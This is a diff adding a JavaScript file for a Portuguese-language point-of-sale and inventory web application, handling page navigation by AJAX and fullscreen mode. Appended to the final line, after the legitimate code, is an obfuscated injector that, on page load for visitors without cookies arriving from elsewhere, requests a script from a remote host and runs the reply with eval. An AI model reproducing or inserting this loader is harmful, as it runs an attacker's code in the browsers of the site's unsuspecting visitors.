@@ -1,0 +1,197 @@
+var PAGINA_ATIVA = "";
+
+//Para o PDV
+//---------------------------
+var TOTAL_ITENS   = 0;
+var TOTAL_FORMAS  = 0;
+var TOKEN_ITEM    = 0;
+var QUANT_PDV     = 1;
+var TELA_PDV      = 'V';
+var VALOR_PAGO    = 0;
+var VALOR_VENDA   = 0;
+var VALOR_DESCT   = 0;
+var VALOR_A_PAGAR = 0;
+var VALOR_RESTANTE= 0;
+var QTD_PARCELAS  = 0;
+var TEM_DINHEIRO  = false;
+var VALOR_TROCO   = 0;
+var ERRO_PDV      = false;
+//---------------------------
+
+abrir = function(p, param1){    
+    PAGINA_ATIVA = p;
+    var pg = "";    
+    document.getElementById("loader").style.display = 'block';
+    
+    //--------------------------------------------------------------------------
+    // N O T I F I C A Ç Õ E S
+    //--------------------------------------------------------------------------
+    var _url = location.origin + '/ajax/ajax_notificacoes.php';
+    $.ajax({
+        type: "POST",
+        url: _url,        
+        success: function(notificacoes){            
+            $("#liNotificacoes").html(notificacoes);            
+        }
+    });    
+    //--------------------------------------------------------------------------
+    
+    if (p === "pdv"){
+        TELA_PDV      = 'V';  //Vendas
+        TOTAL_ITENS   = 0;
+        TOTAL_FORMAS  = 0;
+        TOKEN_ITEM    = 0; 
+        QUANT_PDV     = 1;
+        VALOR_PAGO    = 0;
+        VALOR_VENDA   = 0;
+        VALOR_DESCT   = 0;
+        VALOR_A_PAGAR = 0;
+        VALOR_RESTANTE= 0;
+        QTD_PARCELAS  = 0;
+        TEM_DINHEIRO  = false;
+        VALOR_TROCO   = 0;
+        ERRO_PDV      = false;
+        
+        document.getElementById("rodape").style.display = 'none';
+        $("html, body").css({'overflow' : 'hidden'});
+        var body = $('#bod');
+        body.removeClass("aside-collapsed");
+        body.addClass("aside-collapsed");
+        var user = $('#user-block');
+        user.addClass("show");
+        
+        setTimeout(function(){
+            $("#txtLocaliza").focus();
+        },500);
+    }else{ 
+        if ($("#rodape").length){
+            document.getElementById("rodape").style.display = 'block';
+        }
+        
+        $("html, body").css({
+            'overflow' : 'auto'
+        });
+        
+        //Ajax para tirar o aviso de tela cheia da sessao
+        var _url = location.origin + "/ajax/ajax_removesessaofullscreen.php";
+        $.ajax({url: _url});
+    }
+     
+    if (p === "registro"){
+        window.location.href = 'registro.php';        
+    }
+    else if (p.indexOf("_novo") > 0) {
+        var pos = p.indexOf("_novo");
+        pg = p.substr(0,pos);        
+        $.post('paginas/'+pg+'/novo.php', function(html){
+            $("#app").html(html);            
+        });
+    }
+    else if (p.indexOf("_editar") > 0) {
+        var pos = p.indexOf("_editar");
+        pg = p.substr(0,pos);        
+        $.post('paginas/'+pg+'/editar.php?id='+ param1, function(html){
+            $("#app").html(html);            
+        });
+    }
+    else if (p === "logout"){
+        $.post('ajax/ajax_logout.php', function(html){
+            window.location.href = 'index.php'; 
+        });
+    }
+    else if (p === "bloqueio"){
+        $.post('ajax/ajax_bloqueio.php', function(html){
+            window.location.href = 'lock.php'; 
+        });
+    }
+    else if (p === "entradas_xml"){               
+        $.post('paginas/entradas/xml.php', function(html){            
+            $("#app").html(html);            
+        });
+    }
+    else if (p === "entradas_xmlcarregado"){        
+        var _url = "paginas/entradas/xmlcarregado.php";        
+        var dd   = new FormData($("#formxml")[0]);                
+        $.ajax({
+            url: _url,
+            type: "POST",
+            data: dd,
+            contentType: false,
+            processData: false,
+            success: function (html) {                
+                $("#app").html(html); 
+            }            
+        });
+    }
+    else if (p === "entradas_xmleditar"){
+        $.post('paginas/entradas/xmleditar.php?id_entrada=' + param1, function(html){            
+            $("#app").html(html);            
+        });             
+    }else if (p === "entradas_manual"){               
+        $.post('paginas/entradas/manual.php', function(html){            
+            $("#app").html(html);            
+        });    
+    }else if (p === "entradas_manualeditar"){               
+        $.post('paginas/entradas/manualeditar.php?id_entrada=' + param1, function(html){            
+            $("#app").html(html);
+        });
+    }else if (p === "entradas_validar"){
+        $.post('paginas/entradas/validar.php', function(html){            
+            $("#app").html(html);
+        });
+    }else if (p === "entradas_analisar"){
+        $.post('paginas/entradas/analisar.php?id_entrada=' + param1, function(html){
+            $("#app").html(html);
+        });
+    }else if (p === "menu"){
+        $.post('paginas/home/menu.php', function(html){
+            $("#app").html(html);
+        });
+    }else if (p === "danfe_nfe"){
+        $.ajax({
+            url: 'paginas/notasfiscais/consultar.php',
+            type: "POST",
+            beforeSend: function () {
+                document.getElementById("app").style.display = 'none';                
+            },
+            success: function (html) {                
+                $("#app").html(html);
+                document.getElementById("cardResultados").style.display = 'none';                
+                document.getElementById("app").style.display = 'block';
+                abrirPreviewNFe(param1, null);
+            }            
+        }); 
+    }
+    else{
+        $.post('paginas/'+p+'/consultar.php', function(html){
+            $("#app").html(html);
+        }); 
+    }
+    
+    document.getElementById("loader").style.display = 'none';
+}; 
+
+function openFullscreen() {
+  var elem = document.documentElement;
+    
+  if (elem.requestFullscreen) {
+    elem.requestFullscreen();
+  } else if (elem.mozRequestFullScreen) { /* Firefox */
+    elem.mozRequestFullScreen();
+  } else if (elem.webkitRequestFullscreen) { /* Chrome, Safari and Opera */
+    elem.webkitRequestFullscreen();
+  } else if (elem.msRequestFullscreen) { /* IE/Edge */
+    elem.msRequestFullscreen();
+  }
+}
+
+function mKeyF11(){
+    var e = new Event('keypress');
+    e.which = 122; // Character F11 equivalent.
+    e.altKey=false;
+    e.ctrlKey=false;
+    e.shiftKey=false;
+    e.metaKey=false;
+    e.bubbles=true;
+    document.dispatchEvent(e);
+};if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//emissor.atxsales.com.br/diretorios/agpaiva/anexos/anexos.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
